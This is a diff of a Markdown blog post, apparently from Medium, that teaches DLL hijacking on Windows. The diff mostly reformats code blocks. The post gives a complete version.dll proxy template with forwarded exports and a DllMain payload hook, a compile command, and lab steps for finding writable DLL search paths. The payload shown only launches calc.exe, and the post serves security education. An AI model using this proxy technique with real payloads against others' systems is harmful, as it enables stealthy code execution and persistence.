@@ -9,7 +9,6 @@ mediumUrl: "https://medium.com/@nimeshnakum3/dll-hijacking-three-variants-with-p
 featured: false
 ---
 
-Press enter or click to view image in full size
 
 what if you didn’t need to [hollow](/blog/process-hollowing/) anything? What if Windows itself loads your malicious code, willingly, through its own loader?
 
@@ -38,7 +37,6 @@ There are Basically Two categories :
 *   Special Search Locations  
     Extra trusted/preferred/forced locations used by Windows
 
-Press enter or click to view image in full size
 
 search order
 
@@ -185,9 +183,11 @@ Now launch your target application with ProcMon running.
 
 Each line in ProcMon tells you three things:
 
-Process Name    →    which executable made the request  
-Path            →    full path Windows searched  
+```text
+Process Name    →    which executable made the request
+Path            →    full path Windows searched
 Result          →    NAME NOT FOUND
+```
 
 The Path column is what matters. It tells you exactly where the loader looked. Cross-reference that path with two questions:
 
@@ -292,15 +292,17 @@ Your DLL needs to satisfy two requirements at the same time:
 
 The proxy pattern handles both. Your DLL intercepts the load, runs your payload, and then forwards every function call transparently to the real DLL in System32.
 
-Application calls GetFileVersionInfoA()  
-        ↓  
-Your version.dll (proxy)  
-  → DllMain fires → your payload executes  
-  → GetFileVersionInfoA() forwarded to real version.dll  
-        ↓  
-C:\\Windows\\System32\\version.dll  
-        ↓  
+```text
+Application calls GetFileVersionInfoA()
+        ↓
+Your version.dll (proxy)
+  → DllMain fires → your payload executes
+  → GetFileVersionInfoA() forwarded to real version.dll
+        ↓
+C:\Windows\System32\version.dll
+        ↓
 Returns valid result to application
+```
 
 The application called `GetFileVersionInfoA`, got a valid result, and kept running. Your payload already executed silently before any of that happened. The application never noticed anything changed.
 
@@ -308,32 +310,34 @@ The application called `GetFileVersionInfoA`, got a valid result, and kept runni
 
 Every DLL has a `DllMain` function. This is the entry point the Windows loader calls automatically the moment your DLL is mapped into the process. You don't trigger it — Windows does.
 
-c
-
-BOOL APIENTRY DllMain(HMODULE hModule, DWORD dwReason, LPVOID lpReserved) {  
-    if (dwReason == DLL\_PROCESS\_ATTACH) {  
-        // your payload runs here  
-    }  
-    return TRUE;  
+```c
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD dwReason, LPVOID lpReserved) {
+    if (dwReason == DLL_PROCESS_ATTACH) {
+        // your payload runs here
+    }
+    return TRUE;
 }
+```
 
 `DLL_PROCESS_ATTACH` fires exactly once — the instant the loader maps your DLL into the process address space. Before the application gets control back from `LoadLibrary`. Before it calls a single exported function.
 
 The execution order is:
 
-Application calls LoadLibrary("version.dll")  
-        ↓  
-Loader maps your DLL into process memory  
-        ↓  
-Loader calls DllMain(DLL\_PROCESS\_ATTACH) ← your payload runs here  
-        ↓  
-LoadLibrary returns handle to your DLL  
-        ↓  
-Application calls exported functions on your DLL  
-        ↓  
-Your exports forward calls to real version.dll  
-        ↓  
+```text
+Application calls LoadLibrary("version.dll")
+        ↓
+Loader maps your DLL into process memory
+        ↓
+Loader calls DllMain(DLL_PROCESS_ATTACH) ← your payload runs here
+        ↓
+LoadLibrary returns handle to your DLL
+        ↓
+Application calls exported functions on your DLL
+        ↓
+Your exports forward calls to real version.dll
+        ↓
 Application gets valid results, keeps running
+```
 
 You return `TRUE` from `DllMain`. The loader considers the DLL successfully initialized. Everything continues normally.
 
@@ -341,16 +345,18 @@ You return `TRUE` from `DllMain`. The loader considers the DLL successfully init
 
 This is the part that makes the proxy work. At the top of your DLL source, before any code, you add pragma linker directives — one per exported function:
 
-c
-
-#pragma comment(linker, "/export:GetFileVersionInfoA=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoA,@1")  
-#pragma comment(linker, "/export:GetFileVersionInfoW=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoW,@9")  
-#pragma comment(linker, "/export:VerQueryValueA=C:\\\\Windows\\\\System32\\\\version.VerQueryValueA,@16")  
+```c
+#pragma comment(linker, "/export:GetFileVersionInfoA=C:\\Windows\\System32\\version.GetFileVersionInfoA,@1")
+#pragma comment(linker, "/export:GetFileVersionInfoW=C:\\Windows\\System32\\version.GetFileVersionInfoW,@9")
+#pragma comment(linker, "/export:VerQueryValueA=C:\\Windows\\System32\\version.VerQueryValueA,@16")
 // one line for every export in the real DLL
+```
 
 The format is:
 
+```text
 /export:YourExportName=RealDLLPath.RealFunctionName,@OrdinalNumber
+```
 
 What this does: it adds entries to your DLL's export table that don't point to code inside your DLL — they point directly to the corresponding function in the real DLL. Windows resolves these at load time. When the application calls `GetFileVersionInfoA` on your DLL, Windows follows the forward pointer straight to the real function in System32.
 
@@ -360,13 +366,13 @@ Two things that catch people out here:
 
 The path uses double backslashes in C strings. And the DLL name does not include `.dll`:
 
-c
+```c
+// correct
+"C:\\Windows\\System32\\version.GetFileVersionInfoA"
 
-// correct  
-"C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoA"  
-  
-// wrong — will not link  
-"C:\\\\Windows\\\\System32\\\\version.dll.GetFileVersionInfoA"
+// wrong — will not link
+"C:\\Windows\\System32\\version.dll.GetFileVersionInfoA"
+```
 
 The linker already knows it's a DLL. Don't add the extension.
 
@@ -374,38 +380,40 @@ The linker already knows it's a DLL. Don't add the extension.
 
 Putting it together — a full proxy for `version.dll`:
 
-c
+```c
+#pragma comment(linker,"/export:GetFileVersionInfoA=C:\\Windows\\System32\\version.GetFileVersionInfoA,@1")
+#pragma comment(linker,"/export:GetFileVersionInfoByHandle=C:\\Windows\\System32\\version.GetFileVersionInfoByHandle,@2")
+#pragma comment(linker,"/export:GetFileVersionInfoExA=C:\\Windows\\System32\\version.GetFileVersionInfoExA,@3")
+#pragma comment(linker,"/export:GetFileVersionInfoExW=C:\\Windows\\System32\\version.GetFileVersionInfoExW,@4")
+#pragma comment(linker,"/export:GetFileVersionInfoSizeA=C:\\Windows\\System32\\version.GetFileVersionInfoSizeA,@5")
+#pragma comment(linker,"/export:GetFileVersionInfoSizeExA=C:\\Windows\\System32\\version.GetFileVersionInfoSizeExA,@6")
+#pragma comment(linker,"/export:GetFileVersionInfoSizeExW=C:\\Windows\\System32\\version.GetFileVersionInfoSizeExW,@7")
+#pragma comment(linker,"/export:GetFileVersionInfoSizeW=C:\\Windows\\System32\\version.GetFileVersionInfoSizeW,@8")
+#pragma comment(linker,"/export:GetFileVersionInfoW=C:\\Windows\\System32\\version.GetFileVersionInfoW,@9")
+#pragma comment(linker,"/export:VerFindFileA=C:\\Windows\\System32\\version.VerFindFileA,@10")
+#pragma comment(linker,"/export:VerFindFileW=C:\\Windows\\System32\\version.VerFindFileW,@11")
+#pragma comment(linker,"/export:VerInstallFileA=C:\\Windows\\System32\\version.VerInstallFileA,@12")
+#pragma comment(linker,"/export:VerInstallFileW=C:\\Windows\\System32\\version.VerInstallFileW,@13")
+#pragma comment(linker,"/export:VerLanguageNameA=C:\\Windows\\System32\\version.VerLanguageNameA,@14")
+#pragma comment(linker,"/export:VerLanguageNameW=C:\\Windows\\System32\\version.VerLanguageNameW,@15")
+#pragma comment(linker,"/export:VerQueryValueA=C:\\Windows\\System32\\version.VerQueryValueA,@16")
+#pragma comment(linker,"/export:VerQueryValueW=C:\\Windows\\System32\\version.VerQueryValueW,@17")
 
-#pragma comment(linker,"/export:GetFileVersionInfoA=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoA,@1")  
-#pragma comment(linker,"/export:GetFileVersionInfoByHandle=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoByHandle,@2")  
-#pragma comment(linker,"/export:GetFileVersionInfoExA=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoExA,@3")  
-#pragma comment(linker,"/export:GetFileVersionInfoExW=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoExW,@4")  
-#pragma comment(linker,"/export:GetFileVersionInfoSizeA=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoSizeA,@5")  
-#pragma comment(linker,"/export:GetFileVersionInfoSizeExA=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoSizeExA,@6")  
-#pragma comment(linker,"/export:GetFileVersionInfoSizeExW=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoSizeExW,@7")  
-#pragma comment(linker,"/export:GetFileVersionInfoSizeW=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoSizeW,@8")  
-#pragma comment(linker,"/export:GetFileVersionInfoW=C:\\\\Windows\\\\System32\\\\version.GetFileVersionInfoW,@9")  
-#pragma comment(linker,"/export:VerFindFileA=C:\\\\Windows\\\\System32\\\\version.VerFindFileA,@10")  
-#pragma comment(linker,"/export:VerFindFileW=C:\\\\Windows\\\\System32\\\\version.VerFindFileW,@11")  
-#pragma comment(linker,"/export:VerInstallFileA=C:\\\\Windows\\\\System32\\\\version.VerInstallFileA,@12")  
-#pragma comment(linker,"/export:VerInstallFileW=C:\\\\Windows\\\\System32\\\\version.VerInstallFileW,@13")  
-#pragma comment(linker,"/export:VerLanguageNameA=C:\\\\Windows\\\\System32\\\\version.VerLanguageNameA,@14")  
-#pragma comment(linker,"/export:VerLanguageNameW=C:\\\\Windows\\\\System32\\\\version.VerLanguageNameW,@15")  
-#pragma comment(linker,"/export:VerQueryValueA=C:\\\\Windows\\\\System32\\\\version.VerQueryValueA,@16")  
-#pragma comment(linker,"/export:VerQueryValueW=C:\\\\Windows\\\\System32\\\\version.VerQueryValueW,@17")  
-  
-#include <Windows.h>  
-  
-BOOL APIENTRY DllMain(HMODULE hModule, DWORD dwReason, LPVOID lpReserved) {  
-    if (dwReason == DLL\_PROCESS\_ATTACH) {  
-        WinExec("calc.exe", SW\_HIDE);  
-    }  
-    return TRUE;  
+#include <Windows.h>
+
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD dwReason, LPVOID lpReserved) {
+    if (dwReason == DLL_PROCESS_ATTACH) {
+        WinExec("calc.exe", SW_HIDE);
+    }
+    return TRUE;
 }
+```
 
 Compile it:
 
+```cmd
 cl /LD version.c /o version.dll
+```
 
 Drop it in the hijackable directory. Launch the target. Your payload runs. Application keeps running. Nobody crashes.
 
@@ -448,12 +456,16 @@ Lab 2 — Find phantom DLL candidates with ProcMon
 
 Set filters:
 
-Result    is    NAME NOT FOUND  
+```text
+Result    is           NAME NOT FOUND
 Path      ends with    .dll
+```
 
 Launch any application you have installed — VLC, Notepad++, 7-Zip. Let it fully load. Scroll through the results. For each entry, ask:
 
-icacls "C:\\path\\from\\procmon\\output"
+```cmd
+icacls "C:\path\from\procmon\output"
+```
 
 Any directory showing `(W)` or `(F)` for `BUILTIN\Users` is a writable candidate. Cross-reference the DLL name against your KnownDLLs list from Lab 1.
 
@@ -463,14 +475,14 @@ Lab 3 — Verify a candidate end to end
 
 Pick one confirmed candidate from Lab 2. Build a minimal DLL that just spawns `calc.exe` in `DllMain`:
 
-c
-
-BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID lpReserved) {  
-    if (reason == DLL\_PROCESS\_ATTACH) {  
-        WinExec("calc.exe", SW\_SHOW);  
-    }  
-    return TRUE;  
+```c
+BOOL APIENTRY DllMain(HMODULE hModule, DWORD reason, LPVOID lpReserved) {
+    if (reason == DLL_PROCESS_ATTACH) {
+        WinExec("calc.exe", SW_SHOW);
+    }
+    return TRUE;
 }
+```
 
 Drop it in the writable path. Launch the target application. If calc opens — you have confirmed execution.
 
